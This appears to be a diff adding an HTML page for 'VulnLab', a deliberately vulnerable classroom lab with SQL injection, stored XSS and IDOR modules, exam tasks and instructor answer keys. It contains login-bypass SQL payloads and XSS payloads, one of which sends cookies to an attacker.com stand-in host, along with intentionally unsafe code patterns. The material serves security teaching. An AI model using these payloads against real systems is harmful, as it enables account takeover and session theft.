@@ -1,0 +1,1013 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>VulnLab — Cybersecurity Training Platform</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=DM+Sans:wght@300;400;500;600&family=DM+Mono:wght@400;500&family=Syne:wght@700;800&display=swap" rel="stylesheet">
+<style>
+  :root {
+    --bg:        #f5f6f8;
+    --surface:   #ffffff;
+    --surface2:  #f0f2f5;
+    --border:    #e2e6ed;
+    --border2:   #cdd3dc;
+    --ink:       #1a1f2e;
+    --ink2:      #4a5568;
+    --ink3:      #8a96a8;
+    --red:       #e53e3e;
+    --red-soft:  #fff5f5;
+    --red-mid:   #fed7d7;
+    --blue:      #2b6cb0;
+    --blue-soft: #ebf4ff;
+    --blue-mid:  #bee3f8;
+    --green:     #276749;
+    --green-soft:#f0fff4;
+    --green-mid: #c6f6d5;
+    --amber:     #b45309;
+    --amber-soft:#fffbeb;
+    --amber-mid: #fde68a;
+    --accent:    #d63031;
+    --accent2:   #0984e3;
+    --shadow-sm: 0 1px 3px rgba(0,0,0,0.08), 0 1px 2px rgba(0,0,0,0.05);
+    --shadow:    0 4px 12px rgba(0,0,0,0.08), 0 2px 4px rgba(0,0,0,0.05);
+    --radius:    8px;
+    --radius-lg: 12px;
+  }
+  * { margin:0; padding:0; box-sizing:border-box; }
+  html { scroll-behavior:smooth; }
+  body {
+    background:var(--bg);
+    color:var(--ink);
+    font-family:'DM Sans',sans-serif;
+    font-size:14px;
+    line-height:1.6;
+    min-height:100vh;
+  }
+
+  /* ── TOPBAR ── */
+  .topbar {
+    background:var(--surface);
+    border-bottom:1px solid var(--border);
+    padding:0 28px;
+    height:60px;
+    display:flex;
+    align-items:center;
+    gap:14px;
+    position:sticky;
+    top:0;
+    z-index:200;
+    box-shadow:var(--shadow-sm);
+  }
+  .logo {
+    font-family:'Syne',sans-serif;
+    font-weight:800;
+    font-size:20px;
+    letter-spacing:-0.5px;
+    display:flex;
+    align-items:center;
+  }
+  .logo-vuln { color:var(--accent); }
+  .logo-lab  { color:var(--ink); }
+  .logo-dot {
+    width:7px;height:7px;background:var(--accent);border-radius:50%;
+    margin:0 2px 10px 2px;display:inline-block;
+  }
+  .chip {
+    display:inline-flex;align-items:center;gap:5px;
+    padding:3px 10px;border-radius:99px;
+    font-size:11px;font-weight:600;letter-spacing:0.3px;
+    font-family:'DM Mono',monospace;
+  }
+  .chip-red   { background:var(--red-mid);   color:var(--red); }
+  .chip-green { background:var(--green-mid); color:var(--green); }
+  .topbar-right { margin-left:auto; display:flex; align-items:center; gap:10px; }
+  .user-pill {
+    display:flex;align-items:center;gap:7px;
+    background:var(--surface2);border:1px solid var(--border);
+    border-radius:99px;padding:5px 12px 5px 6px;
+    font-size:12px;font-weight:500;color:var(--ink2);
+  }
+  .user-avatar {
+    width:24px;height:24px;border-radius:50%;
+    background:linear-gradient(135deg,#667eea,#764ba2);
+    font-size:10px;color:white;
+    display:flex;align-items:center;justify-content:center;
+    font-weight:700;
+  }
+
+  /* ── LAYOUT ── */
+  .layout { display:flex; min-height:calc(100vh - 60px); }
+  .sidebar {
+    width:220px;
+    background:var(--surface);
+    border-right:1px solid var(--border);
+    padding:20px 12px;
+    flex-shrink:0;
+    position:sticky;
+    top:60px;
+    height:calc(100vh - 60px);
+    overflow-y:auto;
+  }
+  .sidebar-section {
+    font-size:10px;font-weight:700;letter-spacing:1.2px;
+    color:var(--ink3);text-transform:uppercase;
+    padding:0 8px;margin-bottom:6px;margin-top:20px;
+  }
+  .sidebar-section:first-child { margin-top:0; }
+  .nav-item {
+    display:flex;align-items:center;gap:9px;
+    padding:9px 10px;border-radius:var(--radius);
+    cursor:pointer;transition:all 0.15s;
+    font-size:13.5px;font-weight:500;color:var(--ink2);
+    border:1px solid transparent;margin-bottom:2px;
+    user-select:none;
+  }
+  .nav-item:hover { background:var(--surface2);color:var(--ink); }
+  .nav-item.active {
+    background:var(--red-soft);color:var(--red);
+    border-color:var(--red-mid);font-weight:600;
+  }
+  .nav-icon {
+    width:28px;height:28px;border-radius:6px;
+    display:flex;align-items:center;justify-content:center;
+    font-size:15px;background:var(--surface2);flex-shrink:0;
+  }
+  .nav-item.active .nav-icon { background:var(--red-mid); }
+  .sev-dot { width:6px;height:6px;border-radius:50%;margin-left:auto;flex-shrink:0; }
+
+  /* ── MAIN ── */
+  .main { flex:1; padding:28px 32px; max-width:960px; }
+  .page-header {
+    margin-bottom:24px;padding-bottom:20px;
+    border-bottom:1px solid var(--border);
+    display:flex;align-items:flex-start;justify-content:space-between;gap:16px;
+  }
+  .page-title {
+    font-family:'Syne',sans-serif;font-weight:800;font-size:24px;
+    letter-spacing:-0.5px;color:var(--ink);margin-bottom:4px;
+  }
+  .page-sub { font-size:13px;color:var(--ink3);font-weight:400; }
+  .vuln-badge {
+    display:inline-flex;align-items:center;gap:6px;
+    background:var(--red-soft);border:1px solid var(--red-mid);color:var(--red);
+    font-family:'DM Mono',monospace;font-size:11px;font-weight:500;
+    padding:5px 12px;border-radius:6px;white-space:nowrap;
+  }
+
+  /* ── PANELS ── */
+  .panel { display:none; }
+  .panel.active { display:block; animation:fadeIn 0.25s ease; }
+  @keyframes fadeIn { from{opacity:0;transform:translateY(6px)} to{opacity:1;transform:translateY(0)} }
+
+  /* ── CARDS ── */
+  .card {
+    background:var(--surface);border:1px solid var(--border);
+    border-radius:var(--radius-lg);padding:22px;
+    margin-bottom:18px;box-shadow:var(--shadow-sm);
+  }
+  .card-header {
+    display:flex;align-items:center;gap:8px;
+    margin-bottom:16px;padding-bottom:12px;border-bottom:1px solid var(--border);
+  }
+  .card-title {
+    font-family:'DM Mono',monospace;font-size:11px;font-weight:500;
+    letter-spacing:0.8px;text-transform:uppercase;color:var(--ink3);
+  }
+  .card-icon {
+    width:22px;height:22px;border-radius:5px;
+    display:flex;align-items:center;justify-content:center;
+    font-size:12px;background:var(--surface2);
+  }
+
+  /* ── FORMS ── */
+  .field { margin-bottom:14px; }
+  label { display:block;font-size:12px;font-weight:600;color:var(--ink2);margin-bottom:5px;letter-spacing:0.2px; }
+  input[type="text"],input[type="password"],input[type="file"],textarea,select {
+    width:100%;background:var(--surface);border:1.5px solid var(--border);
+    color:var(--ink);font-family:'DM Sans',sans-serif;font-size:13.5px;
+    padding:9px 13px;border-radius:var(--radius);
+    transition:border-color 0.15s,box-shadow 0.15s;outline:none;display:block;
+  }
+  input:focus,textarea:focus {
+    border-color:var(--accent2);
+    box-shadow:0 0 0 3px rgba(9,132,227,0.12);
+  }
+  input[type="file"] { background:var(--surface2);padding:8px 12px;font-size:12.5px;color:var(--ink2); }
+  textarea { resize:vertical; }
+
+  /* ── BUTTONS ── */
+  .btn {
+    display:inline-flex;align-items:center;gap:7px;
+    padding:9px 18px;border-radius:var(--radius);
+    font-family:'DM Sans',sans-serif;font-size:13.5px;font-weight:600;
+    cursor:pointer;transition:all 0.15s;border:none;letter-spacing:0.1px;
+  }
+  .btn-primary { background:var(--accent);color:white;box-shadow:0 2px 6px rgba(214,48,49,0.3); }
+  .btn-primary:hover { background:#c0392b;box-shadow:0 4px 12px rgba(214,48,49,0.4);transform:translateY(-1px); }
+  .btn-secondary { background:var(--surface2);color:var(--ink2);border:1.5px solid var(--border); }
+  .btn-secondary:hover { background:var(--border);color:var(--ink); }
+  .btn-blue { background:var(--accent2);color:white;box-shadow:0 2px 6px rgba(9,132,227,0.3); }
+  .btn-blue:hover { background:#0773c5;transform:translateY(-1px); }
+
+  /* ── ALERTS ── */
+  .alert {
+    display:flex;gap:12px;padding:13px 16px;
+    border-radius:var(--radius);font-size:13px;margin-bottom:18px;line-height:1.6;
+  }
+  .alert-icon { font-size:16px;flex-shrink:0;margin-top:1px; }
+  .alert-content { flex:1; }
+  .alert-title { font-weight:600;margin-bottom:2px; }
+  .alert-warn   { background:var(--amber-soft);border:1px solid var(--amber-mid);color:var(--amber); }
+  .alert-info   { background:var(--blue-soft); border:1px solid var(--blue-mid); color:var(--blue); }
+
+  /* ── OUTPUT ── */
+  .output {
+    background:var(--surface2);border:1.5px solid var(--border);border-radius:var(--radius);
+    padding:13px 16px;font-family:'DM Mono',monospace;font-size:12.5px;
+    line-height:1.75;color:var(--ink2);min-height:52px;word-break:break-all;
+    transition:border-color 0.2s,background 0.2s;white-space:pre-wrap;
+  }
+  .output.success { background:var(--green-soft);border-color:var(--green-mid);color:var(--green); }
+  .output.error   { background:var(--red-soft);  border-color:var(--red-mid);  color:var(--red); }
+  .output.warn    { background:var(--amber-soft); border-color:var(--amber-mid);color:var(--amber); }
+
+  /* ── CODE BLOCK ── */
+  .code-block {
+    background:#1e2433;border-radius:var(--radius);padding:16px 18px;
+    font-family:'DM Mono',monospace;font-size:12px;line-height:1.85;
+    color:#a8b3cf;overflow-x:auto;
+  }
+  .c-comment { color:#636e84; }
+  .c-var     { color:#f1c40f; }
+  .c-string  { color:#a8ff78; }
+  .c-danger  { color:#ff6b6b;font-weight:500; }
+  .c-ok      { color:#69db7c; }
+
+  /* ── URL BAR ── */
+  .url-bar {
+    display:flex;align-items:center;gap:8px;
+    background:var(--surface2);border:1.5px solid var(--border);
+    border-radius:var(--radius);padding:8px 13px;margin-bottom:16px;
+    font-family:'DM Mono',monospace;font-size:12px;color:var(--blue);
+  }
+  .url-label {
+    color:var(--ink3);font-size:10px;font-weight:600;letter-spacing:0.5px;
+    text-transform:uppercase;border-right:1px solid var(--border2);
+    padding-right:8px;font-family:'DM Sans',sans-serif;
+  }
+  .url-bar input {
+    border:none;background:transparent;padding:0;
+    font-family:'DM Mono',monospace;font-size:12px;color:var(--blue);
+    width:50px;display:inline;
+  }
+  .url-bar input:focus { box-shadow:none;border:none; }
+
+  /* ── SEVERITY ── */
+  .sev {
+    display:inline-flex;align-items:center;gap:4px;
+    padding:3px 9px;border-radius:5px;
+    font-size:11px;font-weight:700;font-family:'DM Mono',monospace;letter-spacing:0.3px;
+  }
+  .sev-critical { background:#fff5f5;color:#c53030;border:1px solid #feb2b2; }
+  .sev-high     { background:#fffaf0;color:#c05621;border:1px solid #fbd38d; }
+  .sev-medium   { background:#fffff0;color:#975a16;border:1px solid #fef08a; }
+  .sev-low      { background:#ebf4ff;color:#2b6cb0;border:1px solid #bee3f8; }
+
+  /* ── GRID ── */
+  .grid-2 { display:grid;grid-template-columns:1fr 1fr;gap:20px; }
+  @media(max-width:700px){.grid-2{grid-template-columns:1fr;}}
+
+  /* ── PROFILE ── */
+  .profile-card {
+    background:var(--surface);border:1.5px solid var(--border);
+    border-radius:var(--radius-lg);padding:18px;margin-bottom:14px;
+    display:flex;gap:14px;align-items:center;box-shadow:var(--shadow-sm);
+  }
+  .avatar {
+    width:46px;height:46px;border-radius:50%;
+    background:linear-gradient(135deg,#667eea,#764ba2);
+    display:flex;align-items:center;justify-content:center;
+    font-family:'Syne',sans-serif;font-weight:800;font-size:18px;
+    color:white;flex-shrink:0;
+  }
+  .profile-name { font-size:15px;font-weight:600;color:var(--ink); }
+  .profile-role { font-size:12px;color:var(--ink3);margin-top:1px; }
+
+  /* ── COMMENTS ── */
+  .comment { background:var(--surface);border:1px solid var(--border);border-radius:var(--radius);padding:13px 16px;margin-bottom:8px; }
+  .comment-author { font-size:11.5px;font-weight:600;color:var(--accent2);font-family:'DM Mono',monospace;margin-bottom:5px; }
+  .comment-body   { font-size:13.5px;color:var(--ink); }
+
+  /* ── FILE LIST ── */
+  .file-item {
+    display:flex;align-items:center;gap:10px;padding:10px 13px;
+    background:var(--surface2);border:1px solid var(--border);
+    border-radius:var(--radius);margin-bottom:6px;font-size:13px;
+  }
+  .file-name { font-family:'DM Mono',monospace;color:var(--blue);font-size:12px;flex:1; }
+  .file-size { font-size:11px;color:var(--ink3);font-family:'DM Mono',monospace; }
+
+  /* ── ANSWER KEY ── */
+  details {
+    background:var(--green-soft);border:1px dashed #9ae6b4;
+    border-radius:var(--radius);overflow:hidden;
+  }
+  summary {
+    padding:11px 16px;cursor:pointer;font-size:12px;font-weight:600;
+    color:var(--green);font-family:'DM Mono',monospace;letter-spacing:0.4px;
+    user-select:none;list-style:none;display:flex;align-items:center;gap:8px;
+  }
+  summary::before { content:'▶';font-size:9px;transition:transform 0.2s; }
+  details[open] summary::before { transform:rotate(90deg); }
+  .answer-body { padding:0 16px 16px;border-top:1px dashed #9ae6b4; }
+  .answer-section { margin-top:12px; }
+  .answer-label {
+    font-size:11px;font-weight:700;letter-spacing:0.5px;text-transform:uppercase;
+    color:var(--green);font-family:'DM Mono',monospace;margin-bottom:5px;
+  }
+  .answer-body p  { font-size:13px;color:var(--ink2);line-height:1.65;margin-bottom:4px; }
+  .answer-body li { font-size:13px;color:var(--ink2);line-height:1.65;margin-left:16px;margin-bottom:3px; }
+  code {
+    background:#1e2433;color:#a8ff78;font-family:'DM Mono',monospace;
+    font-size:11.5px;padding:1px 6px;border-radius:4px;
+  }
+
+  /* ── HOME MODULES ── */
+  .module-grid { display:grid;grid-template-columns:repeat(auto-fill,minmax(170px,1fr));gap:14px; }
+  .module-card {
+    background:var(--surface);border:1.5px solid var(--border);
+    border-radius:var(--radius-lg);padding:20px 16px;cursor:pointer;
+    transition:all 0.18s;text-align:center;box-shadow:var(--shadow-sm);
+  }
+  .module-card:hover { border-color:var(--accent);transform:translateY(-3px);box-shadow:var(--shadow); }
+  .module-card .m-icon { font-size:32px;margin-bottom:11px;display:block; }
+  .module-card .m-name {
+    font-family:'Syne',sans-serif;font-size:12px;font-weight:800;
+    color:var(--ink);margin-bottom:5px;letter-spacing:-0.2px;
+  }
+  .module-card .m-desc { font-size:11px;color:var(--ink3);line-height:1.5;margin-bottom:10px; }
+
+  /* ── TERMINAL ── */
+  .terminal {
+    background:#0f1117;border-radius:var(--radius);padding:16px 18px;
+    font-family:'DM Mono',monospace;font-size:12px;line-height:1.85;
+    color:#8892a4;overflow-x:auto;
+  }
+  .t-prompt  { color:#4a5568; }
+  .t-cmd     { color:#e2e8f0; }
+  .t-out     { color:#68d391; }
+  .t-warn    { color:#f6ad55; }
+  .t-comment { color:#4a5568; }
+
+  .hint { font-size:12px;color:var(--ink3);margin-top:6px;font-family:'DM Mono',monospace;line-height:1.6; }
+  .hint.danger { color:var(--red); }
+  .hint.info   { color:var(--blue); }
+  hr { border:none;border-top:1px solid var(--border);margin:20px 0; }
+  ::-webkit-scrollbar { width:6px;height:6px; }
+  ::-webkit-scrollbar-track { background:var(--surface2); }
+  ::-webkit-scrollbar-thumb { background:var(--border2);border-radius:3px; }
+</style>
+</head>
+<body>
+
+<!-- TOPBAR -->
+<header class="topbar">
+  <div class="logo">
+    <span class="logo-vuln">Vuln</span><span class="logo-lab">Lab</span><span class="logo-dot"></span>
+  </div>
+  <span class="chip chip-red">⚠ INTENTIONALLY VULNERABLE</span>
+  <span class="chip chip-green">✓ EDUCATION ONLY</span>
+  <div class="topbar-right">
+    <div class="user-pill">
+      <div class="user-avatar" id="avatar-initials">?</div>
+      <span id="topbar-user">Not logged in</span>
+    </div>
+  </div>
+</header>
+
+<!-- LAYOUT -->
+<div class="layout">
+
+  <!-- SIDEBAR -->
+  <nav class="sidebar">
+    <div class="sidebar-section">Navigation</div>
+    <div class="nav-item active" onclick="showTab('home',this)">
+      <div class="nav-icon">🏠</div>Dashboard
+    </div>
+    <div class="sidebar-section">Modules</div>
+    <div class="nav-item" onclick="showTab('sqli',this)">
+      <div class="nav-icon">💉</div>SQL Injection<span class="sev-dot" style="background:#c53030"></span>
+    </div>
+    <div class="nav-item" onclick="showTab('xss',this)">
+      <div class="nav-icon">📜</div>Stored XSS<span class="sev-dot" style="background:#c05621"></span>
+    </div>
+    <div class="nav-item" onclick="showTab('idor',this)">
+      <div class="nav-icon">🔓</div>IDOR<span class="sev-dot" style="background:#c05621"></span>
+    </div>
+    <div class="nav-item" onclick="showTab('login',this)">
+      <div class="nav-icon">🔑</div>Weak Login<span class="sev-dot" style="background:#975a16"></span>
+    </div>
+    <div class="nav-item" onclick="showTab('upload',this)">
+      <div class="nav-icon">📁</div>File Upload<span class="sev-dot" style="background:#c05621"></span>
+    </div>
+    <div class="sidebar-section">Severity Legend</div>
+    <div style="padding:4px 8px;display:flex;flex-direction:column;gap:6px;">
+      <span class="sev sev-critical">● CRITICAL</span>
+      <span class="sev sev-high">● HIGH</span>
+      <span class="sev sev-medium">● MEDIUM</span>
+      <span class="sev sev-low">● LOW</span>
+    </div>
+  </nav>
+
+  <!-- MAIN -->
+  <main class="main">
+
+    <!-- HOME -->
+    <div id="tab-home" class="panel active">
+      <div class="page-header">
+        <div>
+          <div class="page-title">Cybersecurity Training Lab</div>
+          <div class="page-sub">Deliberately vulnerable web app for classroom penetration testing exercises</div>
+        </div>
+      </div>
+      <div class="alert alert-warn">
+        <span class="alert-icon">⚠</span>
+        <div class="alert-content">
+          <div class="alert-title">Educational Use Only</div>
+          All vulnerabilities are intentional. Use only in a controlled classroom environment. Never deploy on public servers or practice on real websites.
+        </div>
+      </div>
+      <div class="card">
+        <div class="card-header"><div class="card-icon">🎯</div><div class="card-title">Vulnerability Modules</div></div>
+        <div class="module-grid">
+          <div class="module-card" onclick="showTabByName('sqli')">
+            <span class="m-icon">💉</span>
+            <div class="m-name">SQL INJECTION</div>
+            <div class="m-desc">Login bypass via unsanitised query</div>
+            <span class="sev sev-critical">CRITICAL</span>
+          </div>
+          <div class="module-card" onclick="showTabByName('xss')">
+            <span class="m-icon">📜</span>
+            <div class="m-name">STORED XSS</div>
+            <div class="m-desc">Script injection via comment field</div>
+            <span class="sev sev-high">HIGH</span>
+          </div>
+          <div class="module-card" onclick="showTabByName('idor')">
+            <span class="m-icon">🔓</span>
+            <div class="m-name">IDOR</div>
+            <div class="m-desc">Access other users' private data</div>
+            <span class="sev sev-high">HIGH</span>
+          </div>
+          <div class="module-card" onclick="showTabByName('login')">
+            <span class="m-icon">🔑</span>
+            <div class="m-name">WEAK LOGIN</div>
+            <div class="m-desc">No rate limiting, default creds</div>
+            <span class="sev sev-medium">MEDIUM</span>
+          </div>
+          <div class="module-card" onclick="showTabByName('upload')">
+            <span class="m-icon">📁</span>
+            <div class="m-name">FILE UPLOAD</div>
+            <div class="m-desc">Unrestricted upload → RCE</div>
+            <span class="sev sev-high">HIGH</span>
+          </div>
+        </div>
+      </div>
+      <div class="card">
+        <div class="card-header"><div class="card-icon">📋</div><div class="card-title">Exam Task Checklist — Part B</div></div>
+        <div class="terminal">
+          <div><span class="t-prompt">student@vulnlab:~$ </span><span class="t-cmd">cat exam_tasks.txt</span></div><br>
+          <div><span class="t-out">[Task 1]</span> SQL Injection  — Explain flow · Write payload · Impact · Mitigate · Severity</div>
+          <div><span class="t-out">[Task 2]</span> Stored XSS    — Identify · Write payload · Explain impact · Mitigate · Severity</div>
+          <div><span class="t-out">[Task 3]</span> IDOR          — Identification · Severity · Fix for Login + XSS vuln</div>
+          <div><span class="t-out">[Task 4]</span> Weak Login    — Identify vulns · Attack path · Exploit approach · Fixes · Severity</div>
+          <div><span class="t-out">[Task 5]</span> File Upload   — Pentest approach · Vulnerabilities · Mini CVSS report</div>
+          <br><div><span class="t-prompt">student@vulnlab:~$ </span><span class="t-warn">Select a module from the sidebar to begin ↑</span></div>
+        </div>
+      </div>
+    </div>
+
+    <!-- SQL INJECTION -->
+    <div id="tab-sqli" class="panel">
+      <div class="page-header">
+        <div>
+          <div class="page-title">SQL Injection</div>
+          <div class="page-sub">Login form — error messages visible, no input validation, raw query concatenation</div>
+        </div>
+        <div class="vuln-badge">CWE-89 · OWASP A03</div>
+      </div>
+      <div class="alert alert-info">
+        <span class="alert-icon">📋</span>
+        <div class="alert-content">
+          <div class="alert-title">Exam Tasks</div>
+          (1) Explain SQL Injection flow &nbsp;·&nbsp; (2) Write a sample payload &nbsp;·&nbsp; (3) Explain impact &nbsp;·&nbsp; (4) Suggest mitigation &nbsp;·&nbsp; (5) Assign severity
+        </div>
+      </div>
+      <div class="grid-2">
+        <div>
+          <div class="card">
+            <div class="card-header"><div class="card-icon">🔐</div><div class="card-title">Vulnerable Login Form</div></div>
+            <div class="url-bar"><span class="url-label">URL</span> http://test-site.com/login</div>
+            <div class="field">
+              <label>Username</label>
+              <input type="text" id="sqli-user" placeholder="Enter username" />
+            </div>
+            <div class="field">
+              <label>Password</label>
+              <input type="password" id="sqli-pass" placeholder="Enter password" />
+            </div>
+            <button class="btn btn-primary" onclick="doSQLiLogin()">Login →</button>
+            <div class="hint danger" style="margin-top:10px">💡 Try username: <code>admin' --</code> &nbsp;or&nbsp; <code>' OR '1'='1</code></div>
+          </div>
+          <div class="card">
+            <div class="card-header"><div class="card-icon">📤</div><div class="card-title">Server Response</div></div>
+            <div class="output" id="sqli-output">Waiting for login attempt...</div>
+          </div>
+        </div>
+        <div>
+          <div class="card">
+            <div class="card-header"><div class="card-icon">🔍</div><div class="card-title">Vulnerable Query — Live Preview</div></div>
+            <div class="code-block">
+              <span class="c-comment">-- Vulnerable PHP pseudocode:</span><br>
+              <span class="c-var">$query</span> = <span class="c-string">"SELECT * FROM users WHERE username='"</span><br>
+              &nbsp;&nbsp;&nbsp;&nbsp;&nbsp;+ <span class="c-var">$username</span> + <span class="c-string">"' AND password='"</span> + <span class="c-var">$password</span> + <span class="c-string">"'"</span>;<br><br>
+              <span class="c-comment">-- Live query with your input:</span><br>
+              <span id="sqli-live-query" class="c-danger">SELECT * FROM users WHERE username='?' AND password='?'</span>
+            </div>
+          </div>
+          <div class="card">
+            <div class="card-header"><div class="card-icon">📖</div><div class="card-title">Instructor Answer Key</div></div>
+            <details>
+              <summary>Reveal Answers</summary>
+              <div class="answer-body">
+                <div class="answer-section"><div class="answer-label">1. SQL Injection Flow</div>
+                  <p>User input is directly concatenated into the SQL query without sanitisation. An attacker injects SQL syntax to alter the query's logic and bypass authentication.</p></div>
+                <div class="answer-section"><div class="answer-label">2. Sample Payloads</div>
+                  <p>Username: <code>admin' --</code> — comments out the password check</p>
+                  <p>Username: <code>' OR '1'='1</code> — always-true condition</p></div>
+                <div class="answer-section"><div class="answer-label">3. Impact</div>
+                  <p>Authentication bypass, data exfiltration, DB manipulation, privilege escalation, full system compromise.</p></div>
+                <div class="answer-section"><div class="answer-label">4. Mitigation</div>
+                  <li>Use parameterised queries / prepared statements</li>
+                  <li>Never concatenate raw user input into SQL</li>
+                  <li>Least-privilege DB accounts &amp; WAF</li></div>
+                <div class="answer-section"><div class="answer-label">5. Severity</div>
+                  <p>CVSS Score: ~9.8 &nbsp;<span class="sev sev-critical">CRITICAL</span></p></div>
+              </div>
+            </details>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- XSS -->
+    <div id="tab-xss" class="panel">
+      <div class="page-header">
+        <div>
+          <div class="page-title">Stored XSS</div>
+          <div class="page-sub">Comment field injection — input reflects directly, script executes for all viewers</div>
+        </div>
+        <div class="vuln-badge">CWE-79 · OWASP A03</div>
+      </div>
+      <div class="alert alert-info">
+        <span class="alert-icon">📋</span>
+        <div class="alert-content">
+          <div class="alert-title">Exam Tasks</div>
+          (1) Identify vulnerability &nbsp;·&nbsp; (2) Write payload &nbsp;·&nbsp; (3) Explain impact &nbsp;·&nbsp; (4) Suggest mitigation &nbsp;·&nbsp; (5) Assign severity
+        </div>
+      </div>
+      <div class="grid-2">
+        <div>
+          <div class="card">
+            <div class="card-header"><div class="card-icon">💬</div><div class="card-title">Comment Submission</div></div>
+            <div class="field">
+              <label>Your Name</label>
+              <input type="text" id="xss-name" value="Student" />
+            </div>
+            <div class="field">
+              <label>Comment</label>
+              <textarea id="xss-comment" rows="3" placeholder="Enter your comment..."></textarea>
+            </div>
+            <button class="btn btn-blue" onclick="postComment()">Post Comment →</button>
+            <div class="hint danger" style="margin-top:10px">⚠ Try: <code>&lt;script&gt;alert('Hacked!')&lt;/script&gt;</code></div>
+            <div class="hint info">Or: <code>&lt;img src=x onerror="alert(document.cookie)"&gt;</code></div>
+          </div>
+          <div class="card">
+            <div class="card-header"><div class="card-icon">📋</div><div class="card-title">Comment Thread <span style="color:var(--red);font-size:11px;margin-left:6px">(raw innerHTML — VULNERABLE)</span></div></div>
+            <div id="xss-comments">
+              <div class="comment">
+                <div class="comment-author">admin · 2 hours ago</div>
+                <div class="comment-body">Welcome to the comment section!</div>
+              </div>
+            </div>
+          </div>
+        </div>
+        <div>
+          <div class="card">
+            <div class="card-header"><div class="card-icon">🔍</div><div class="card-title">Vulnerable vs Safe Code</div></div>
+            <div class="code-block">
+              <span class="c-comment">// ❌ Vulnerable — raw innerHTML:</span><br>
+              <span class="c-var">div.innerHTML</span> = <span class="c-string">"&lt;b&gt;"</span> + <span class="c-danger">name</span> + <span class="c-string">"&lt;/b&gt;: "</span> + <span class="c-danger">comment</span>;<br><br>
+              <span class="c-comment">// ✅ Safe alternatives:</span><br>
+              <span class="c-var">div.textContent</span> = comment; <span class="c-comment">// plain text only</span><br>
+              <span class="c-var">div.innerHTML</span> = <span class="c-ok">DOMPurify</span>.sanitize(comment);<br><br>
+              <span class="c-comment">// Server-side encoding (PHP):</span><br>
+              <span class="c-ok">htmlspecialchars</span>(<span class="c-var">$input</span>, ENT_QUOTES);
+            </div>
+          </div>
+          <div class="card">
+            <div class="card-header"><div class="card-icon">📖</div><div class="card-title">Instructor Answer Key</div></div>
+            <details>
+              <summary>Reveal Answers</summary>
+              <div class="answer-body">
+                <div class="answer-section"><div class="answer-label">1. Vulnerability</div>
+                  <p>Stored XSS — input stored in the database and rendered into the page HTML without encoding or sanitisation.</p></div>
+                <div class="answer-section"><div class="answer-label">2. Payloads</div>
+                  <p><code>&lt;script&gt;alert('XSS')&lt;/script&gt;</code></p>
+                  <p><code>&lt;img src=x onerror=alert(1)&gt;</code></p>
+                  <p><code>&lt;script&gt;document.location='http://attacker.com/?c='+document.cookie&lt;/script&gt;</code></p></div>
+                <div class="answer-section"><div class="answer-label">3. Impact</div>
+                  <p>Session hijacking, credential theft, page defacement, drive-by malware, CSRF attacks on behalf of victim.</p></div>
+                <div class="answer-section"><div class="answer-label">4. Mitigation</div>
+                  <li>Use <code>textContent</code> instead of <code>innerHTML</code></li>
+                  <li>HTML-encode all user output server-side</li>
+                  <li>Implement strict Content Security Policy (CSP)</li>
+                  <li>Use DOMPurify for rich-text scenarios</li></div>
+                <div class="answer-section"><div class="answer-label">5. Severity</div>
+                  <p>CVSS ~6.1–8.8 &nbsp;<span class="sev sev-high">HIGH</span></p>
+                  <p style="margin-top:6px"><strong>Most Dangerous Finding:</strong> Stored XSS — persists in DB, affects every user who views the page.</p></div>
+              </div>
+            </details>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- IDOR -->
+    <div id="tab-idor" class="panel">
+      <div class="page-header">
+        <div>
+          <div class="page-title">IDOR — Insecure Direct Object Reference</div>
+          <div class="page-sub">Profile pages accessed by sequential IDs with no authorisation check</div>
+        </div>
+        <div class="vuln-badge">CWE-639 · OWASP A01</div>
+      </div>
+      <div class="alert alert-info">
+        <span class="alert-icon">📋</span>
+        <div class="alert-content">
+          <div class="alert-title">Exam Tasks</div>
+          (1) Identification &nbsp;·&nbsp; (2) Severity &nbsp;·&nbsp; (3) Suggest one simple fix for Login issue and XSS vulnerability
+        </div>
+      </div>
+      <div class="grid-2">
+        <div>
+          <div class="card">
+            <div class="card-header"><div class="card-icon">👤</div><div class="card-title">Profile Viewer</div></div>
+            <div class="url-bar">
+              <span class="url-label">URL</span>
+              http://test-site.com/profile?id=
+              <input type="text" id="idor-id" value="10" onchange="loadProfile()" />
+              <button class="btn btn-secondary" onclick="loadProfile()" style="padding:4px 10px;font-size:11px;margin-left:4px">Go</button>
+            </div>
+            <div id="idor-profile"></div>
+            <div class="hint danger">⚠ Change the ID — try 10, 11, 12, 13 to view other users' private data</div>
+          </div>
+        </div>
+        <div>
+          <div class="card">
+            <div class="card-header"><div class="card-icon">🗄</div><div class="card-title">Users Table (Exposed for Learning)</div></div>
+            <div class="code-block" style="font-size:11.5px">
+              <span class="c-comment">-- users table (no auth check on endpoint):</span><br>
+              <span class="c-ok">id=10</span> | alice   | alice@corp.com   | salary: $75,000  | SSN: 123-45-6789<br>
+              <span class="c-ok">id=11</span> | bob     | bob@corp.com     | salary: $92,000  | SSN: 987-65-4321<br>
+              <span class="c-ok">id=12</span> | charlie | charlie@corp.com | salary: $61,000  | SSN: 555-44-3333<br>
+              <span class="c-danger">id=13</span> | admin   | admin@corp.com   | salary: $150,000 | SSN: 000-00-0001<br><br>
+              <span class="c-danger">⚠ Any user can access ANY profile by changing the ID!</span>
+            </div>
+          </div>
+          <div class="card">
+            <div class="card-header"><div class="card-icon">📖</div><div class="card-title">Instructor Answer Key</div></div>
+            <details>
+              <summary>Reveal Answers</summary>
+              <div class="answer-body">
+                <div class="answer-section"><div class="answer-label">1. Identification</div>
+                  <p>IDOR — the application uses a user-controlled parameter (<code>id</code>) to fetch profile data without verifying the requesting user is authorised to view that specific record.</p></div>
+                <div class="answer-section"><div class="answer-label">2. Severity</div>
+                  <p>CVSS ~6.5 &nbsp;<span class="sev sev-high">HIGH</span> — PII, salary, and SSN exposed to any authenticated user.</p></div>
+                <div class="answer-section"><div class="answer-label">3. Fixes</div>
+                  <li>Server-side: verify session user == requested profile ID before serving data</li>
+                  <li>Use UUIDs or non-sequential indirect references instead of integer IDs</li>
+                  <li><strong>Login fix:</strong> enforce strong passwords, MFA, rate limiting, account lockout</li>
+                  <li><strong>XSS fix:</strong> HTML-encode all output; add Content Security Policy header</li></div>
+              </div>
+            </details>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- WEAK LOGIN -->
